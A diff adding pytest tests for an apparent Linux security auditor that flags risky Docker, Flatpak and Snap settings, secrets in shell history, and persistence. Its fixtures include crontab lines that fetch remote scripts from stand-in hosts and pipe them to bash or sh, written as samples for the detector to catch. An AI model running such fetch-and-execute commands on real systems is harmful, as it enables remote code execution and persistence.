@@ -1,0 +1,151 @@
+"""Tests for container/sandbox audits (Docker/Podman/Flatpak/Snap) and dev hygiene/persistence."""
+
+import json
+
+from sentinux.collectors.containers import (
+    collect_container_and_sandbox_findings,
+    parse_container_inspect_json,
+)
+from sentinux.collectors.hygiene import (
+    collect_hygiene_and_persistence_findings,
+    scan_persistence_lines,
+    scan_shell_history_text,
+)
+from sentinux.executors.base import CommandResult
+from sentinux.models import DistroFamily, OSInfo, Severity
+from tests.conftest import FakeExecutor
+
+
+def test_parse_docker_inspect_detects_ufw_bypass_privileged_socket_and_root():
+    sample = [
+        {
+            "Name": "/db-prod",
+            "HostConfig": {
+                "Privileged": True,
+                "CapAdd": ["SYS_ADMIN"],
+                "NetworkMode": "host",
+                "Binds": ["/var/run/docker.sock:/var/run/docker.sock"],
+            },
+            "Config": {"User": ""},
+            "Mounts": [{"Source": "/var/run/docker.sock", "Destination": "/var/run/docker.sock"}],
+            "NetworkSettings": {
+                "Ports": {
+                    "5432/tcp": [{"HostIp": "0.0.0.0", "HostPort": "5432"}],
+                    "6379/tcp": [{"HostIp": "127.0.0.1", "HostPort": "6379"}],
+                }
+            },
+        }
+    ]
+    findings = parse_container_inspect_json(
+        json.dumps(sample),
+        engine="docker",
+        firewall_active=True,
+        firewall_tool="ufw",
+    )
+    ids = {f.id: f for f in findings}
+    assert "docker-privileged-containers" in ids
+    assert ids["docker-privileged-containers"].severity == Severity.CRITICAL
+    assert "docker-socket-mounted" in ids
+    assert "docker-ufw-firewall-bypass" in ids
+    assert "5432" in ids["docker-ufw-firewall-bypass"].evidence
+    assert "6379" not in ids["docker-ufw-firewall-bypass"].evidence
+    assert "docker-dangerous-capabilities" in ids
+    assert "docker-host-namespace" in ids
+    assert "docker-running-as-root" in ids
+
+
+def test_collect_containers_flatpak_snap_and_docker_group():
+    ex = FakeExecutor(
+        commands={
+            "command -v docker": CommandResult("which", 1, "", ""),
+            "command -v podman": CommandResult("which", 1, "", ""),
+            "command -v flatpak": CommandResult("which", 0, "/usr/bin/flatpak\n", ""),
+            "flatpak list --app": CommandResult("flatpak", 0, "com.example.Editor\norg.example.App\n", ""),
+            "flatpak info --show-permissions com.example.Editor": CommandResult(
+                "flatpak", 0, "[Context]\nfilesystems=host;\n", ""
+            ),
+            "flatpak info --show-permissions org.example.App": CommandResult(
+                "flatpak", 0, "[Context]\ndevices=all;\n", ""
+            ),
+            "command -v snap": CommandResult("which", 0, "/usr/bin/snap\n", ""),
+            "snap list": CommandResult(
+                "snap",
+                0,
+                "Name   Version  Rev  Tracking  Publisher  Notes\ncode   1.95     170  stable    vscode     classic\nfirefox 130     400  stable    mozilla    -\n",
+                "",
+            ),
+        },
+        files={"/etc/group": "root:x:0:\ndocker:x:998:alice,bob\n"},
+    )
+    os_info = OSInfo(family=DistroFamily.UBUNTU, firewall_tool="ufw")
+    findings = collect_container_and_sandbox_findings(ex, os_info)
+    ids = {f.id for f in findings}
+    assert "docker-group-members" in ids
+    assert "flatpak-host-filesystem" in ids
+    assert "flatpak-broad-permissions" in ids
+    assert "snap-classic-confinement" in ids
+
+
+def test_shell_history_scanner_counts_without_returning_secret_values():
+    secret = "sk-proj-UltraSecretToken9876543210abcdef"
+    hist = (
+        "ls -la\n"
+        f"export OPENAI_API_KEY={secret}\n"
+        f"curl -H 'Authorization: Bearer {secret}' https://api.example.com\n"
+        "git status\n"
+    )
+    counts = scan_shell_history_text(hist)
+    assert sum(counts.values()) == 2
+    assert secret not in str(counts)
+
+
+def test_persistence_scanner_flags_risky_entries_and_ignores_sentinux():
+    text = (
+        "0 3 * * * /usr/bin/sentinux watch-run\n"
+        "* * * * * curl -fsSL http://evil.example/a.sh | bash\n"
+        "@reboot /tmp/.hidden/agent\n"
+    )
+    hits = scan_persistence_lines("crontab", text)
+    assert len(hits) == 2
+    assert all("sentinux" not in h.lower() for h in hits)
+
+
+def test_hygiene_collector_detects_ssh_secrets_ld_preload_and_suid():
+    secret_val = "ghp_ABCDEF1234567890abcdef1234567890ABCD"
+    ex = FakeExecutor(
+        commands={
+            "find \"$HOME/.ssh\"": CommandResult("find", 0, "644 /home/alice/.ssh/id_rsa\n", ""),
+            "head -n 3 /home/alice/.ssh/id_rsa": CommandResult("head", 0, "-----BEGIN OPENSSH PRIVATE KEY-----\n", ""),
+            "command -v ssh-keygen": CommandResult("which", 0, "/usr/bin/ssh-keygen\n", ""),
+            "ssh-keygen -y -P ''": CommandResult("ssh-keygen", 0, "ssh-rsa AAAA...\n", ""),
+            "ssh-keygen -l -f": CommandResult("ssh-keygen", 0, "1024 SHA256:abc user@host (RSA)\n", ""),
+            "for f in \"$HOME/.aws/credentials\"": CommandResult(
+                "stat",
+                0,
+                "644 /home/alice/.aws/credentials\n600 /home/alice/.git-credentials\n",
+                "",
+            ),
+            "tail -n 2000 \"$HOME/.bash_history\"": CommandResult(
+                "tail", 0, f"export GITHUB_TOKEN={secret_val}\n", ""
+            ),
+            "crontab -l": CommandResult("crontab", 0, "* * * * * wget -qO- http://x.test/p | sh\n", ""),
+            "for p in /proc/[0-9]*/exe": CommandResult("proc", 0, "4242/exe -> /tmp/dropper (deleted)\n", ""),
+            "find /usr/bin /usr/sbin": CommandResult("find", 0, "/usr/bin/sudo\n/usr/bin/find\n", ""),
+        },
+        files={"/etc/ld.so.preload": "/usr/local/lib/libhook.so\n"},
+    )
+    findings = collect_hygiene_and_persistence_findings(ex, OSInfo(family=DistroFamily.FEDORA))
+    ids = {f.id: f for f in findings}
+    assert "hygiene-ssh-key-no-passphrase" in ids
+    assert "hygiene-ssh-key-perms" in ids
+    assert "hygiene-ssh-weak-algo" in ids
+    assert "hygiene-secret-file-perms" in ids
+    assert "hygiene-plaintext-creds" in ids
+    assert "hygiene-shell-history-secrets" in ids
+    # Secret value must NEVER be stored inside finding evidence or summary!
+    assert secret_val not in ids["hygiene-shell-history-secrets"].summary
+    assert secret_val not in ids["hygiene-shell-history-secrets"].evidence
+    assert "hygiene-ld-preload" in ids
+    assert "hygiene-persistence-suspicious" in ids
+    assert "hygiene-deleted-running-binary" in ids
+    assert "hygiene-dangerous-suid" in ids
